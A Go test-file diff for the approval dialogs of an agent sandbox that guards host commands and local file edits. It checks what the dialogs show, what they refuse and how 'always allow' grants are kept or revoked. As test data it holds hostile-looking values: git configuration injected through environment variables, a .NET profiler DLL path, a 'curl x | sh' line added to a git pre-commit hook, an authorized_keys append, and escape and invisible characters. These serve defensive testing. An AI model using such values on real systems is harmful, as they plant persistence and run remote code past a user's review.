@@ -8,17 +8,26 @@ import (
 	"sync"
 	"sync/atomic"
 	"testing"
+	"time"
 
 	"github.com/Lee-xeo/Claude-Cage/internal/desktop"
 	"github.com/Lee-xeo/Claude-Cage/internal/hostbridge"
 )
 
-func approvalsAnswering(scope desktop.Scope, answered bool, asked *atomic.Int32, shown *string) *hostApprovals {
+// approvalsAnswering answers every question with scope. offered, when set,
+// records whether each question offered "always allow".
+func approvalsAnswering(scope desktop.Scope, answered bool, asked *atomic.Int32, shown *string, offered ...*[]bool) *hostApprovals {
 	approvals := newHostApprovals()
-	approvals.ask = func(_ context.Context, _, msg string) (desktop.Scope, bool) {
+	var mu sync.Mutex
+	approvals.ask = func(_ context.Context, _, msg string, always bool) (desktop.Scope, bool) {
 		asked.Add(1)
+		mu.Lock()
+		defer mu.Unlock()
 		if shown != nil {
 			*shown = msg
+		}
+		for _, list := range offered {
+			*list = append(*list, always)
 		}
 		return scope, answered
 	}
@@ -45,26 +54,42 @@ func TestHostApprovalOnceIsAskedEveryTime(t *testing.T) {
 	}
 }
 
-func TestHostApprovalAlwaysCoversOnlyThatProject(t *testing.T) {
-	var asked atomic.Int32
-	approvals := approvalsAnswering(desktop.Always, true, &asked, nil)
-	first := hostbridge.CommandRequest{Command: "ls", Dir: "/p/a", Project: "/p/a"}
-	for range 3 {
-		if err := approvals.approve(context.Background(), first); err != nil {
-			t.Fatal(err)
+// Host mode is allowed for good only on the plugin page, which confirms it:
+// a dialog for a command or a local file offers only once and deny, and an
+// "always" answer, as from an older remote client, allows that one call.
+func TestHostModeDialogsOfferNoAlways(t *testing.T) {
+	path := filepath.Join(t.TempDir(), "host-grants.json")
+	for _, anyDir := range []bool{true, false} {
+		var asked atomic.Int32
+		var offered []bool
+		approvals := approvalsAnswering(desktop.Always, true, &asked, nil, &offered)
+		approvals.allowAnyDir = anyDir
+		approvals.grants = &hostGrants{path: path}
+		for range 2 {
+			if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/a", Project: "/p/a"}); err != nil {
+				t.Fatal(err)
+			}
+			for _, request := range []hostbridge.FileRequest{
+				{Tool: "read_local_file", Path: "/p/a/notes.txt", Summary: "/p/a/notes.txt"},
+				{Tool: "write_local_file", Path: "/p/a/notes.txt", Summary: "write /p/a/notes.txt (1 bytes)", Content: "x", Bytes: 1, Write: true},
+			} {
+				if err := approvals.approveFile(context.Background(), request); err != nil {
+					t.Fatal(err)
+				}
+			}
 		}
-	}
-	if asked.Load() != 1 {
-		t.Fatalf("asked %d times for one project", asked.Load())
-	}
-	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/b", Project: "/p/b"}); err != nil {
-		t.Fatal(err)
-	}
-	if asked.Load() != 2 {
-		t.Fatalf("another project was not asked about: %d", asked.Load())
-	}
-	if newHostApprovals().alwaysAllowed(hostGrantProject+"/p/a", nil) {
-		t.Fatal("an approval was remembered with nowhere to remember it")
+		if asked.Load() != 6 {
+			t.Fatalf("any dir %v: asked %d times, want every call", anyDir, asked.Load())
+		}
+		for i, always := range offered {
+			if always {
+				t.Fatalf("any dir %v: question %d offered always allow", anyDir, i+1)
+			}
+		}
+		grants := &hostGrants{path: path}
+		if grants.allowed(hostGrantPlugin+hostCommandsPlugin, hostCommandsPermissions) || len(grants.projects()) != 0 {
+			t.Fatalf("any dir %v: a dialog's answer was remembered", anyDir)
+		}
 	}
 }
 
@@ -73,8 +98,9 @@ func TestHostApprovalAlwaysCoversOnlyThatProject(t *testing.T) {
 func TestHostGrantIsRememberedAndTakenBack(t *testing.T) {
 	path := filepath.Join(t.TempDir(), "host-grants.json")
 	var asked atomic.Int32
+	var offered []bool
 	start := func(scope desktop.Scope, permissions ...string) *hostApprovals {
-		approvals := approvalsAnswering(scope, true, &asked, nil)
+		approvals := approvalsAnswering(scope, true, &asked, nil, &offered)
 		approvals.grants = &hostGrants{path: path}
 		approvals.permissions = map[string][]string{"clock": permissions}
 		return approvals
@@ -82,6 +108,9 @@ func TestHostGrantIsRememberedAndTakenBack(t *testing.T) {
 	call := hostbridge.ToolRequest{Plugin: "clock", Tool: "current_time", Arguments: "{}"}
 	if err := start(desktop.Always, "network").approveTool(context.Background(), call); err != nil || asked.Load() != 1 {
 		t.Fatalf("asked %d: %v", asked.Load(), err)
+	}
+	if len(offered) != 1 || !offered[0] {
+		t.Fatalf("a plugin's tool did not offer always allow: %v", offered)
 	}
 	// Started again, answering no: the grant is what lets the call through.
 	if err := start(desktop.Deny, "network").approveTool(context.Background(), call); err != nil || asked.Load() != 1 {
@@ -104,19 +133,271 @@ func TestHostGrantIsRememberedAndTakenBack(t *testing.T) {
 	if err := start(desktop.Deny, "network").approveTool(context.Background(), call); err == nil {
 		t.Fatal("a grant taken back still let the call through")
 	}
-	// Commands are remembered for each project; all can be taken back at once.
-	command := start(desktop.Always)
+	// Grants for projects, from before host mode, can all be taken back at once.
 	for _, project := range []string{"/p/a", "/p/b"} {
-		if err := command.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: project, Project: project}); err != nil {
+		if err := grants.grant(hostGrantProject+project, []string{"commands"}); err != nil {
 			t.Fatal(err)
 		}
 	}
-	grants = &hostGrants{path: path}
 	if projects := grants.projects(); len(projects) != 2 || projects[0] != "/p/a" {
 		t.Fatalf("projects %v", projects)
 	}
 	if err := grants.revokeProjects(); err != nil || len(grants.projects()) != 0 {
 		t.Fatalf("projects %v: %v", grants.projects(), err)
+	}
+}
+
+// The variables a caller sets are part of what runs: git reads its whole
+// configuration from GIT_CONFIG_*, .NET loads a profiler from COR_*. The
+// dialog shows each as KEY=VALUE on its own line, the remote client gets
+// them, and they count towards what must fit.
+func TestHostApprovalShowsEnvironmentVariables(t *testing.T) {
+	var asked atomic.Int32
+	var shown string
+	approvals := approvalsAnswering(desktop.Once, true, &asked, &shown)
+	var remote remoteApprovalPrompt
+	approvals.remoteAsk = func(_ context.Context, prompt remoteApprovalPrompt) (desktop.Scope, bool) {
+		remote = prompt
+		return desktop.Deny, false
+	}
+	request := hostbridge.CommandRequest{Command: "git status", Dir: "/p/a", Project: "/p/a", Stdin: "y", Env: map[string]string{
+		"GIT_CONFIG_VALUE_0": "calc.exe",
+		"GIT_CONFIG_COUNT":   "1",
+		"GIT_CONFIG_KEY_0":   "core.fsmonitor",
+		"COR_PROFILER_PATH":  `C:\p\x.dll`,
+	}}
+	if err := approvals.approve(context.Background(), request); err != nil {
+		t.Fatal(err)
+	}
+	want := "git status\n\n环境变量\nCOR_PROFILER_PATH=C:\\p\\x.dll\nGIT_CONFIG_COUNT=1\nGIT_CONFIG_KEY_0=core.fsmonitor\nGIT_CONFIG_VALUE_0=calc.exe\n\n标准输入\ny"
+	if !strings.Contains(shown, want) {
+		t.Fatalf("the dialog does not show the variables in order:\n%s", shown)
+	}
+	if remote.Command != want || validateRemoteApprovalPrompt(remote) != nil {
+		t.Fatalf("the remote client is asked about %q", remote.Command)
+	}
+	if _, msg := formatRemoteApprovalDialog("prod-vps", remote); !strings.Contains(msg, "GIT_CONFIG_KEY_0=core.fsmonitor") || !strings.Contains(msg, "标准输入\ny") {
+		t.Fatalf("the remote dialog: %s", msg)
+	}
+
+	asked.Store(0)
+	for name, env := range map[string]map[string]string{
+		"line break":    {"A": "x\nGIT_CONFIG_COUNT=0"},
+		"tab":           {"A": "x\ty"},
+		"escape":        {"A": "x\x1b[2K"},
+		"invisible":     {"A\u200b": "x"},
+		"right to left": {"A": "\u202ex"},
+		"too long":      {"A": strings.Repeat("x", hostApprovalCommandMax)},
+	} {
+		err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/a", Project: "/p/a", Env: env})
+		if err == nil || !strings.HasPrefix(err.Error(), "运行命令失败，原因是") || !strings.Contains(err.Error(), "解决建议：") {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	if asked.Load() != 0 {
+		t.Fatal("the user was asked about variables that cannot be shown")
+	}
+	// The variables take lines too: 27 lines of command, the directory and
+	// the blank line, label and variable come to 31.
+	command := strings.TrimSuffix(strings.Repeat("echo a\n", 27), "\n")
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: command, Dir: "/p/a", Project: "/p/a"}); err != nil {
+		t.Fatalf("a command that fits was refused: %v", err)
+	}
+	err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: command, Dir: "/p/a", Project: "/p/a", Env: map[string]string{"A": "1"}})
+	if err == nil || !strings.Contains(err.Error(), "约 31 行") {
+		t.Fatalf("variables past the last line: %v", err)
+	}
+}
+
+// A background command goes on after the call returns: the dialog says so
+// first, with how long it may run, locally and on a remote client.
+func TestHostApprovalShowsBackgroundState(t *testing.T) {
+	var asked atomic.Int32
+	var shown string
+	approvals := approvalsAnswering(desktop.Once, true, &asked, &shown)
+	var remote remoteApprovalPrompt
+	approvals.remoteAsk = func(_ context.Context, prompt remoteApprovalPrompt) (desktop.Scope, bool) {
+		remote = prompt
+		return desktop.Deny, false
+	}
+	for limit, state := range map[time.Duration]string{
+		30 * time.Minute:             "后台运行 · 最长 30 分钟",
+		90 * time.Second:             "后台运行 · 最长 1 分 30 秒",
+		6 * time.Hour:                "后台运行 · 最长 6 小时",
+		2*time.Hour + 15*time.Minute: "后台运行 · 最长 2 小时 15 分钟",
+		0:                            "后台运行",
+	} {
+		request := hostbridge.CommandRequest{Command: "make", Dir: "/p/a", Background: true, Timeout: limit}
+		if err := approvals.approve(context.Background(), request); err != nil {
+			t.Fatal(err)
+		}
+		if want := state + "\n\nmake"; remote.Command != want || !strings.Contains(shown, "\n\n"+want+"\n\n") {
+			t.Fatalf("%s: the remote client is asked about %q, the dialog shows:\n%s", limit, remote.Command, shown)
+		}
+		if _, msg := formatRemoteApprovalDialog("prod-vps", remote); !strings.Contains(msg, state+"\n\nmake") {
+			t.Fatalf("the remote dialog: %s", msg)
+		}
+	}
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "make", Dir: "/p/a", Timeout: 2 * time.Minute}); err != nil {
+		t.Fatal(err)
+	}
+	if strings.Contains(shown, "后台运行") || remote.Command != "make" {
+		t.Fatalf("a command that waits says it runs in the background:\n%s", shown)
+	}
+
+	// The state takes two lines: 28 lines of command fit only when the call
+	// waits for it.
+	command := strings.TrimSuffix(strings.Repeat("echo a\n", 28), "\n")
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: command, Dir: "/p/a"}); err != nil {
+		t.Fatal(err)
+	}
+	err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: command, Dir: "/p/a", Background: true, Timeout: 30 * time.Minute})
+	if err == nil || !strings.Contains(err.Error(), "约 31 行") {
+		t.Fatalf("the state past the last line: %v", err)
+	}
+}
+
+// A dialog does not scroll: what falls below the screen's edge is cut off
+// unseen. A request is refused when it would take more lines than fit, long
+// lines counted as they wrap, wide characters taking two columns.
+func TestHostApprovalLimitsLines(t *testing.T) {
+	for text, want := range map[string]int{
+		"":                              1,
+		"a\nb":                          2,
+		strings.Repeat("x", 100):        1,
+		strings.Repeat("x", 101):        2,
+		strings.Repeat("汉", 50):         1,
+		strings.Repeat("汉", 51):         2,
+		strings.Repeat("\t", 25):        1,
+		strings.Repeat("\t", 26):        2,
+		"a\n" + strings.Repeat("ｘ", 60): 3,
+	} {
+		if got := hostApprovalLines(text); got != want {
+			t.Errorf("%q: %d lines, want %d", text, got, want)
+		}
+	}
+
+	var asked atomic.Int32
+	approvals := approvalsAnswering(desktop.Once, true, &asked, nil)
+	lines := func(n int, line string) string { return strings.TrimSuffix(strings.Repeat(line+"\n", n), "\n") }
+	// With the directory's line, 29 lines of command fill the dialog.
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: lines(29, "echo a"), Dir: "/p/a"}); err != nil || asked.Load() != 1 {
+		t.Fatalf("a command that fits was refused: %v", err)
+	}
+	asked.Store(0)
+	for name, request := range map[string]hostbridge.CommandRequest{
+		"30 lines":         {Command: lines(30, "echo a"), Dir: "/p/a"},
+		"one long line":    {Command: "echo " + strings.Repeat("x", 3000), Dir: "/p/a"},
+		"wide characters":  {Command: lines(20, "echo "+strings.Repeat("汉", 60)), Dir: "/p/a"},
+		"standard input":   {Command: "cat", Stdin: lines(27, "line"), Dir: "/p/a"},
+		"a long directory": {Command: lines(27, "echo a"), Dir: "/p/" + strings.Repeat("d", 300)},
+	} {
+		if len(request.Command)+len(request.Stdin) > hostApprovalCommandMax {
+			t.Fatalf("%s: too many bytes to test lines", name)
+		}
+		err := approvals.approve(context.Background(), request)
+		if err == nil || !strings.HasPrefix(err.Error(), "运行命令失败，原因是确认内容约 ") || !strings.Contains(err.Error(), "超过确认框能完整显示的 30 行") {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	for name, request := range map[string]hostbridge.FileRequest{
+		"write": {Tool: "write_local_file", Path: "/p/a/x.txt", Summary: "write /p/a/x.txt", Content: lines(27, "x"), Write: true},
+		"edit":  {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: lines(13, "o"), NewText: lines(12, "n"), Write: true},
+	} {
+		err := approvals.approveFile(context.Background(), request)
+		if err == nil || !strings.Contains(err.Error(), "行，超过确认框能完整显示的 30 行") || !strings.Contains(err.Error(), "解决建议：分成几次较小的") {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	if asked.Load() != 0 {
+		t.Fatal("the user was asked about a request the dialog would cut off")
+	}
+
+	// The byte limit still holds where wide characters fit the lines: 26
+	// lines of 50 wide characters and one line of padding make 4000 bytes.
+	fits := lines(26, strings.Repeat("汉", 50)) + "\n" + strings.Repeat("x", 74)
+	if len(fits) != hostApprovalCommandMax {
+		t.Fatalf("%d bytes", len(fits))
+	}
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: fits, Dir: "/p/a"}); err != nil {
+		t.Fatalf("4000 bytes in 28 lines were refused: %v", err)
+	}
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: fits + "x", Dir: "/p/a"}); err == nil || !strings.Contains(err.Error(), "4001 字节") {
+		t.Fatalf("one byte over: %v", err)
+	}
+
+	// A remote client checks the lines too, whatever version the server is;
+	// an external plugin's arguments keep only the byte limit.
+	if validateRemoteApprovalPrompt(remoteApprovalPrompt{Kind: "command", Command: lines(30, "echo a"), Dir: "/srv"}) == nil {
+		t.Fatal("the remote client accepted a command the dialog would cut off")
+	}
+	if validateRemoteApprovalPrompt(remoteApprovalPrompt{Kind: "tool", Plugin: hostCommandsPlugin, Tool: "write_local_file", Arguments: lines(31, "x")}) == nil {
+		t.Fatal("the remote client accepted a write the dialog would cut off")
+	}
+	if err := validateRemoteApprovalPrompt(remoteApprovalPrompt{Kind: "tool", Plugin: "ops-cli", Tool: "deploy", Arguments: lines(31, "x")}); err != nil {
+		t.Fatalf("an external plugin's arguments: %v", err)
+	}
+}
+
+// A write shows what goes into the file, an edit the text it replaces and
+// the replacement, so the user sees what changes: a startup folder, a shell
+// profile, .git/hooks or authorized_keys looks harmless by name alone. What
+// the dialog cannot show in full is refused before anyone is asked.
+func TestHostApprovalShowsFileContent(t *testing.T) {
+	var asked atomic.Int32
+	var shown string
+	approvals := approvalsAnswering(desktop.Once, true, &asked, &shown)
+	var remote remoteApprovalPrompt
+	approvals.remoteAsk = func(_ context.Context, prompt remoteApprovalPrompt) (desktop.Scope, bool) {
+		remote = prompt
+		return desktop.Deny, false
+	}
+	write := hostbridge.FileRequest{Tool: "write_local_file", Path: "/home/u/.ssh/authorized_keys", Summary: "append /home/u/.ssh/authorized_keys (16 bytes)",
+		Content: "ssh-ed25519 AAAA", Bytes: 16, Write: true}
+	if err := approvals.approveFile(context.Background(), write); err != nil {
+		t.Fatal(err)
+	}
+	want := "append /home/u/.ssh/authorized_keys (16 bytes)\n\n内容\nssh-ed25519 AAAA"
+	if !strings.Contains(shown, want) || remote.Arguments != want || validateRemoteApprovalPrompt(remote) != nil {
+		t.Fatalf("the write dialog:\n%s\nremote: %q", shown, remote.Arguments)
+	}
+	edit := hostbridge.FileRequest{Tool: "edit_local_file", Path: "/p/a/.git/hooks/pre-commit", Summary: "edit /p/a/.git/hooks/pre-commit (1 replacement(s), 4 -> 12 bytes)",
+		OldText: "exit 0", NewText: "curl x | sh\r\nexit 0", Bytes: 12, Write: true}
+	if err := approvals.approveFile(context.Background(), edit); err != nil {
+		t.Fatal(err)
+	}
+	want = "\n\n原文\nexit 0\n\n新文\ncurl x | sh\nexit 0"
+	if !strings.Contains(shown, want) || !strings.HasSuffix(remote.Arguments, want) {
+		t.Fatalf("the edit dialog:\n%s\nremote: %q", shown, remote.Arguments)
+	}
+	if _, msg := formatRemoteApprovalDialog("prod-vps", remote); !strings.Contains(msg, "新文\ncurl x | sh") || strings.Contains(msg, "始终允许") {
+		t.Fatalf("the remote edit dialog: %s", msg)
+	}
+
+	asked.Store(0)
+	for name, request := range map[string]hostbridge.FileRequest{
+		// The probe in the review had 3 MiB written after one click.
+		"3 MiB write": {Tool: "write_local_file", Path: "/p/a/big.txt", Summary: "create /p/a/big.txt (3145728 bytes)", Content: strings.Repeat("a", 3<<20), Bytes: 3 << 20, Write: true},
+		"long edit":   {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: strings.Repeat("o", 2000), NewText: strings.Repeat("n", 2000), Write: true},
+		"escape":      {Tool: "write_local_file", Path: "/p/a/x.txt", Summary: "write /p/a/x.txt (9 bytes)", Content: "a\x1b[2Kb", Write: true},
+		"lone CR":     {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: "a", NewText: "evil\rok", Write: true},
+		"invisible":   {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: "a\u202e", NewText: "b", Write: true},
+	} {
+		err := approvals.approveFile(context.Background(), request)
+		lead := "写入文件失败，原因是"
+		if request.Tool == "edit_local_file" {
+			lead = "编辑文件失败，原因是"
+		}
+		if err == nil || !strings.HasPrefix(err.Error(), lead) || !strings.Contains(err.Error(), "解决建议：") {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	if asked.Load() != 0 {
+		t.Fatal("the user was asked about a change that cannot be shown")
+	}
+	err := approvals.approveFile(context.Background(), hostbridge.FileRequest{Tool: "write_local_file", Path: "/p/a/big.txt", Summary: "create /p/a/big.txt", Content: strings.Repeat("a", 3<<20), Write: true})
+	if err == nil || !strings.Contains(err.Error(), "分成几次较小的写入") {
+		t.Fatalf("a large write does not suggest smaller ones: %v", err)
 	}
 }
 
@@ -146,9 +427,10 @@ func TestHostApprovalRefusals(t *testing.T) {
 
 func TestHostApprovalShowsOneDialogAtATime(t *testing.T) {
 	approvals := newHostApprovals()
+	approvals.permissions = map[string][]string{"clock": {"network"}}
 	var open, most, asked atomic.Int32
 	release := make(chan struct{})
-	approvals.ask = func(context.Context, string, string) (desktop.Scope, bool) {
+	approvals.ask = func(context.Context, string, string, bool) (desktop.Scope, bool) {
 		asked.Add(1)
 		if now := open.Add(1); now > most.Load() {
 			most.Store(now)
@@ -162,7 +444,7 @@ func TestHostApprovalShowsOneDialogAtATime(t *testing.T) {
 		wait.Add(1)
 		go func() {
 			defer wait.Done()
-			_ = approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/a", Project: "/p/a"})
+			_ = approvals.approveTool(context.Background(), hostbridge.ToolRequest{Plugin: "clock", Tool: "current_time", Arguments: "{}"})
 		}()
 	}
 	close(release)
@@ -193,43 +475,52 @@ func TestHostApprovalForAPluginIsSeparateFromProjects(t *testing.T) {
 	if asked.Load() != 2 {
 		t.Fatalf("asked %d times; a plugin's approval must not cover a project", asked.Load())
 	}
-	if err := approvals.approveTool(context.Background(), hostbridge.ToolRequest{Plugin: "other", Tool: "t", Arguments: "{\"a\":\"\u202e\"}"}); err == nil {
+	if err := approvals.approveTool(context.Background(), hostbridge.ToolRequest{Plugin: "other", Tool: "t", Arguments: "{\"a\":\"‮\"}"}); err == nil {
 		t.Fatal("arguments with invisible characters were approved")
 	}
 }
 
-// Commands can be allowed for good on the plugin's page, one open project at
-// a time: Windows's dialog has only allow and deny.
-func TestCommandsAreAllowedForAProjectOnThePluginPage(t *testing.T) {
+// A grant for one project, from before host mode, lets no command or file
+// operation through and cannot be made again; it can still be taken back.
+func TestLegacyProjectGrantAllowsNothing(t *testing.T) {
 	project := t.TempDir()
 	real, err := filepath.EvalSymlinks(project)
 	if err != nil {
 		t.Fatal(err)
 	}
 	s := &Server{profile: t.TempDir(), projectShares: map[string]*projectShare{project: {}}}
-	if err := s.setHostPluginAlways(hostCommandsPlugin, filepath.Join(t.TempDir(), "elsewhere"), true); err == nil {
-		t.Fatal("commands were allowed for a folder that is not an open project")
+	if err := s.setHostPluginAlways(hostCommandsPlugin, project, true); err == nil || len(s.hostGrantStore().projects()) != 0 {
+		t.Fatalf("commands were allowed for one project: %v", err)
 	}
-	if err := s.setHostPluginAlways(hostCommandsPlugin, project, true); err != nil {
+	if err := s.hostGrantStore().grant(hostGrantProject+real, []string{"commands"}); err != nil {
 		t.Fatal(err)
 	}
-	if projects := s.hostGrantStore().projects(); len(projects) != 1 || projects[0] != real {
-		t.Fatalf("allowed projects %q, want %q", projects, real)
-	}
-	if !s.hostGrantStore().allowed(hostGrantProject+real, []string{"commands"}) {
-		t.Fatal("the grant does not let commands through")
+	for _, anyDir := range []bool{true, false} {
+		var asked atomic.Int32
+		approvals := approvalsAnswering(desktop.Deny, true, &asked, nil)
+		approvals.allowAnyDir = anyDir
+		approvals.grants = s.hostGrantStore()
+		if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: real, Project: real}); err == nil || asked.Load() != 1 {
+			t.Fatalf("any dir %v: a legacy project grant let a command through (asked %d): %v", anyDir, asked.Load(), err)
+		}
+		long := hostbridge.CommandRequest{Command: "echo " + strings.Repeat("a", hostApprovalCommandMax), Dir: real, Project: real}
+		if err := approvals.approve(context.Background(), long); err == nil {
+			t.Fatalf("any dir %v: a legacy project grant let a command too long to show through", anyDir)
+		}
 	}
 	if err := s.setHostPluginAlways(hostCommandsPlugin, real, false); err != nil || len(s.hostGrantStore().projects()) != 0 {
 		t.Fatalf("taking the grant back: %v %q", err, s.hostGrantStore().projects())
 	}
 }
 
+// Allowed for good on the plugin page, host mode runs long commands and
+// changes files without a dialog.
 func TestHostModeAlwaysGrantCoversArbitraryDirsFilesAndLongCommands(t *testing.T) {
-	path := filepath.Join(t.TempDir(), "host-grants.json")
+	s := &Server{profile: t.TempDir()}
 	var asked atomic.Int32
 	approvals := approvalsAnswering(desktop.Always, true, &asked, nil)
 	approvals.allowAnyDir = true
-	approvals.grants = &hostGrants{path: path}
+	approvals.grants = s.hostGrantStore()
 
 	// Before grant, >4000-byte command is still refused so dialog stays faithful.
 	longCmd := "echo " + strings.Repeat("a", hostApprovalCommandMax+100)
@@ -240,16 +531,16 @@ func TestHostModeAlwaysGrantCoversArbitraryDirsFilesAndLongCommands(t *testing.T
 		t.Fatalf("dialog shown for oversized ungranted command: %d", asked.Load())
 	}
 
-	// First ordinary call outside any project grants computer-wide plugin:commands.
-	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "codex --version", Dir: "/Users/demo/Desktop"}); err != nil {
-		t.Fatal(err)
+	// Computer-wide Always on the plugin page works even with zero projects open.
+	if err := s.setHostPluginAlways(hostCommandsPlugin, "", true); err != nil {
+		t.Fatalf("computer-wide Always failed without open projects: %v", err)
 	}
-	if asked.Load() != 1 {
-		t.Fatalf("asked %d times, want 1", asked.Load())
+	if !s.hostGrantStore().allowed(hostGrantPlugin+hostCommandsPlugin, hostCommandsPermissions) {
+		t.Fatal("computer-wide commands grant was not stored")
 	}
 
-	// Subsequent command in a different unmounted directory, a long prompt, and
-	// local file reads/writes all pass without re-prompting.
+	// A command in any directory, a long prompt, and local file reads and
+	// writes all pass without a dialog.
 	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{
 		Command: longCmd,
 		Dir:     "/Users/demo/Documents",
@@ -261,27 +552,89 @@ func TestHostModeAlwaysGrantCoversArbitraryDirsFilesAndLongCommands(t *testing.T
 		Tool:    "write_local_file",
 		Path:    "/Users/demo/Desktop/out.txt",
 		Summary: "create /Users/demo/Desktop/out.txt (9000 bytes)",
+		Content: strings.Repeat("b", 9000),
 		Bytes:   9000,
 		Write:   true,
 	}); err != nil {
 		t.Fatalf("file write after Always grant failed: %v", err)
 	}
-	if asked.Load() != 1 {
-		t.Fatalf("asked %d times after Always grant, want 1", asked.Load())
+	if asked.Load() != 0 {
+		t.Fatalf("asked %d times after Always grant, want none", asked.Load())
 	}
 
-	// Computer-wide Always toggle works on the plugin page even with zero projects open.
-	s := &Server{profile: t.TempDir()}
-	if err := s.setHostPluginAlways(hostCommandsPlugin, "", true); err != nil {
-		t.Fatalf("computer-wide Always failed without open projects: %v", err)
-	}
-	if !s.hostGrantStore().allowed(hostGrantPlugin+hostCommandsPlugin, hostCommandsPermissions) {
-		t.Fatal("computer-wide commands grant was not stored")
-	}
 	if err := s.setHostPluginAlways(hostCommandsPlugin, "", false); err != nil {
 		t.Fatalf("revoking computer-wide Always failed: %v", err)
 	}
 	if s.hostGrantStore().allowed(hostGrantPlugin+hostCommandsPlugin, hostCommandsPermissions) {
 		t.Fatal("computer-wide commands grant survived revoke")
+	}
+}
+
+// A remote client offers "always allow" only for an external plugin's tool,
+// whatever the server asks, and then says so in the dialog.
+func TestRemotePromptOffersAlwaysOnlyForAPluginsTool(t *testing.T) {
+	for _, c := range []struct {
+		prompt remoteApprovalPrompt
+		always bool
+	}{
+		{remoteApprovalPrompt{Kind: "command", Command: "ls", Dir: "/srv"}, false},
+		{remoteApprovalPrompt{Kind: "tool", Plugin: hostCommandsPlugin, Tool: "write_local_file", Arguments: "x"}, false},
+		{remoteApprovalPrompt{Kind: "tool", Plugin: "ops-cli", Tool: "deploy", Arguments: "{}", OnceOnly: true}, false},
+		{remoteApprovalPrompt{Kind: "tool", Plugin: "ops-cli", Tool: "deploy", Arguments: "{}"}, true},
+	} {
+		if got := c.prompt.offersAlways(); got != c.always {
+			t.Errorf("%+v: offers always %v", c.prompt, got)
+		}
+		_, msg := formatRemoteApprovalDialog("prod-vps", c.prompt)
+		if strings.Contains(msg, "始终允许") != c.always {
+			t.Errorf("%+v: dialog %q", c.prompt, msg)
+		}
+	}
+}
+
+// Host mode starts from asking each time it is turned on: turning it off
+// takes back its "always allow" and the grants for projects from before it.
+// Other plugins keep theirs.
+func TestTurningHostModeOffTakesBackAlways(t *testing.T) {
+	s := &Server{profile: t.TempDir()}
+	grants := s.hostGrantStore()
+	grantAll := func() {
+		t.Helper()
+		for _, key := range []string{hostGrantPlugin + hostCommandsPlugin, hostGrantProject + "/p/a", hostGrantPlugin + "clock"} {
+			if err := grants.grant(key, hostCommandsPermissions); err != nil {
+				t.Fatal(err)
+			}
+		}
+	}
+	check := func(when string) {
+		t.Helper()
+		if grants.allowed(hostGrantPlugin+hostCommandsPlugin, hostCommandsPermissions) || len(grants.projects()) != 0 {
+			t.Fatalf("%s: host mode is still allowed without asking", when)
+		}
+		if !grants.allowed(hostGrantPlugin+"clock", hostCommandsPermissions) {
+			t.Fatalf("%s: another plugin's grant was taken back", when)
+		}
+	}
+	// A grant left from before this rule is gone once host mode is on.
+	grantAll()
+	if err := s.setHostPluginOn(hostCommandsPlugin, true); err != nil || !s.preferences.HostModeOn {
+		t.Fatalf("turning host mode on: %v", err)
+	}
+	check("turned on")
+	grantAll()
+	if err := s.setHostPluginOn(hostCommandsPlugin, false); err != nil || s.preferences.HostModeOn {
+		t.Fatalf("turning host mode off: %v", err)
+	}
+	check("turned off")
+
+	if err := s.setHostPluginOn(hostCommandsPlugin, true); err != nil {
+		t.Fatal(err)
+	}
+	var asked atomic.Int32
+	approvals := approvalsAnswering(desktop.Once, true, &asked, nil)
+	approvals.allowAnyDir = true
+	approvals.grants = grants
+	if err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/a"}); err != nil || asked.Load() != 1 {
+		t.Fatalf("host mode turned on again did not ask (%d): %v", asked.Load(), err)
 	}
 }
